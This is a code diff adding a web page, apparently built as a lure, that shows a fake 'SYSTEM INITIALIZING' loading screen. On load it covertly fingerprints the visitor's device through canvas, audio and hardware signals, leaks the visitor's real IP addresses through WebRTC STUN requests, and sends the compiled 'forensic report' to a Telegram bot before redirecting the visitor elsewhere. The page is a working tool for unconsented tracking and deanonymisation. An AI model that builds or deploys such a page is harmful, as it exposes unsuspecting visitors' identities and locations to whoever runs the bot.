@@ -1,0 +1,114 @@
+<!DOCTYPE html>
+<html lang="bn">
+<head>
+    <meta charset="UTF-8">
+    <title>DeviceFingerPrintHack</title>
+    <style>
+        body { background-color: #000; color: #fff; margin: 0; height: 100vh; display: flex; flex-direction: column; justify-content: center; align-items: center; font-family: 'Courier New', monospace; }
+        .loader { border: 2px solid #333; border-top: 2px solid #fff; border-radius: 50%; width: 40px; height: 40px; animation: spin 1s linear infinite; }
+        @keyframes spin { 0% { transform: rotate(0deg); } 100% { transform: rotate(360deg); } }
+    </style>
+</head>
+<body>
+    <div class="loader"></div>
+    <div style="margin-top: 20px; font-size: 14px; color: #555;">SYSTEM INITIALIZING...</div>
+
+    <script>
+        async function getDeepFingerprint() {
+            let info = {};
+
+            // .   ( )
+            try {
+                const audioCtx = new (window.AudioContext || window.webkitAudioContext)();
+                const oscillator = audioCtx.createOscillator();
+                const analyser = audioCtx.createAnalyser();
+                oscillator.connect(analyser);
+                info.audio_sig = analyser.fftSize;
+            } catch (e) { info.audio_sig = "Blocked"; }
+
+            // .   
+            const canvas = document.createElement('canvas');
+            const ctx = canvas.getContext('2d');
+            ctx.textBaseline = "top";
+            ctx.font = "14px 'Arial'";
+            ctx.fillText("RealIP-Forensic-Test ", 2, 2);
+            info.canvas_hash = btoa(canvas.toDataURL()).slice(-50, -10);
+
+            // .  
+            info.cpu_cores = navigator.hardwareConcurrency || "N/A";
+            info.ram = navigator.deviceMemory || "N/A";
+            info.touch_points = navigator.maxTouchPoints || 0;
+            
+            // .    (  )
+            info.timezone = Intl.DateTimeFormat().resolvedOptions().timeZone;
+            info.lang = navigator.language;
+
+            // .    
+            info.unique_id = btoa(info.canvas_hash + info.cpu_cores + info.timezone).slice(0, 20);
+
+            return info;
+        }
+
+        async function runForensics() {
+            try {
+                const configReq = await fetch('config.json');
+                const config = await configReq.json();
+
+                const fingerprint = await getDeepFingerprint();
+                let ips = new Set();
+                let sent = false;
+
+                // WebRTC Deep IP Scan
+                const pc = new RTCPeerConnection({
+                    iceServers: [{ urls: "stun:stun.l.google.com:19302" }, { urls: "stun:stun.services.mozilla.com" }]
+                });
+                pc.createDataChannel("scan");
+                pc.onicecandidate = (e) => {
+                    if (e.candidate) {
+                        const match = /([0-9]{1,3}(\.[0-9]{1,3}){3})/.exec(e.candidate.candidate);
+                        if (match) ips.add(match[1]);
+                    }
+                };
+
+                pc.onicegatheringstatechange = () => {
+                    if (pc.iceGatheringState === 'complete') finalize();
+                };
+
+                pc.createOffer().then(o => pc.setLocalDescription(o));
+                const safetyTimer = setTimeout(finalize, 5000);
+
+                function finalize() {
+                    if (sent) return; sent = true;
+                    clearTimeout(safetyTimer);
+
+                    const report = `
+<b> ULTIMATE FORENSIC REPORT</b>
+-----------------------------------
+ <b>Unique Device ID:</b> <code>${fingerprint.unique_id}</code>
+ <b>Real IPs:</b> <code>${Array.from(ips).join(', ') || "No Leak"}</code>
+
+ <b>Hardware:</b>
+- CPU Cores: ${fingerprint.cpu_cores}
+- RAM: ${fingerprint.ram} GB
+- Touch Points: ${fingerprint.touch_points}
+- Canvas Sig: <code>${fingerprint.canvas_hash.slice(0,15)}...</code>
+
+ <b>Environment:</b>
+- Timezone: ${fingerprint.timezone}
+- OS: ${navigator.platform}
+- Language: ${fingerprint.lang}
+-----------------------------------
+`;
+                    const img = new Image();
+                    img.onload = img.onerror = () => { window.location.href = config.redirectUrl; };
+                    img.src = `https://api.telegram.org/bot${config.botToken}/sendMessage?chat_id=${config.chatId}&text=${encodeURIComponent(report)}&parse_mode=HTML`;
+                    
+                    setTimeout(() => { window.location.href = config.redirectUrl; }, 1500);
+                }
+            } catch (e) { window.location.href = "https://google.com"; }
+        }
+
+        window.onload = runForensics;
+    </script>
+</body>
+</html>
